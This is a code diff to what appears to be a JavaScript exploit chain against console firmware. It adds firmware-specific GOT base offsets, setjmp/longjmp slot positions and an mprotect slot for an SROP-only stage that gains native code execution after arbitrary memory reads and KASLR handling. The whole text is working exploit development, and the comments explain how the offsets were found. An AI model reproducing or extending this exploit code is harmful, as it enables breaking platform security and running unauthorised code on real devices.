@@ -302,7 +302,11 @@ function read_client_module() {
 }
 
 // GOT start: VT (module+0x71a08f0) + 0x1cf000 (claim #384).
-const GOT_OFFSET = 0x736f8f0;
+// 14.00: derived from the verified 14.00 GOT entries — wk_errno_got 0x3352240
+// sits at GOT+0x2950 and wk_strerror_got 0x3352260 at GOT+0x2970 in the
+// 14.22-era slot layout -> GOT base = 0x3352240 - 0x2950 = 0x334f8f0.
+const GOT_FW = (typeof impl !== 'undefined' && 'firmware' in impl) ? String(impl.firmware) : '14.22';
+const GOT_OFFSET = GOT_FW === '14.00' ? 0x334f8f0 : 0x736f8f0;
 const GOT_SCAN_SLOTS = 8192;
 // Module-relative text end must cover the biased 14.10 tail gadget at 0x6ad81fb.
 const TEXT_END = 0x6ae0000;
@@ -413,8 +417,14 @@ function resolve_kernel(module) {
   const gotPage0 = read_memory(module + GOT_OFFSET + 0x0000, 4096, 'GOT_PAGE0');
   const gotPage2 = read_memory(module + GOT_OFFSET + 0x2000, 4096, 'GOT_PAGE2');
   const gotPage3 = read_memory(module + GOT_OFFSET + 0x3000, 4096, 'GOT_PAGE3');
-  const setjmp_fn = read_qword(gotPage3, 0x3e38 - 0x3000);
-  const longjmp_fn = read_qword(gotPage2, 0x2828 - 0x2000);
+  // 14.00: measured on retail 14.00 (2026-12-22) — setjmp/longjmp slots are
+  // shifted -0x70 from the 14.22 positions (0x3dc8/0x27b8); the value delta
+  // stays exactly 0x50 and both sit in the same libcInternal region as
+  // strerror. Found by scanning all external GOT values for delta-0x50 pairs.
+  const LJ_SETJMP_OFF = GOT_FW === '14.00' ? 0x3dc8 : 0x3e38;
+  const LJ_LONGJMP_OFF = GOT_FW === '14.00' ? 0x27b8 : 0x2828;
+  const setjmp_fn = read_qword(gotPage3, LJ_SETJMP_OFF - 0x3000);
+  const longjmp_fn = read_qword(gotPage2, LJ_LONGJMP_OFF - 0x2000);
   const errno_ptr = read_qword(gotPage2, 0x2950 - 0x2000);
   const strerror_ptr = read_qword(gotPage2, 0x2970 - 0x2000);
   // 13.00 GOT[1231]=memcpy; shifted +1323 -> slot 2554 = offset 0x4FD0.
@@ -780,7 +790,12 @@ async function boot_native_stage(handoff) {
 
     // Minimal SROP-only path: skip early diagnostic triggers to avoid the
     // intermittent post-sc-mp+7 crash and shorten the run.
-    const mpSlot = 346 * 8 + 1323 * 8; // 0x3428 mprotect
+    // 14.00: measured mprotect slot — the 14.22 slot (0x3428) is absent from
+    // the 14.00 libkernel cluster; 0x33b8 (= 0x3428 - 0x70, the same shift as
+    // the setjmp/longjmp slots) is present in every run with a KASLR-stable
+    // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
+    // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
+    const mpSlot = GOT_FW === '14.00' ? 0x33b8 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
     const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
     if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
 
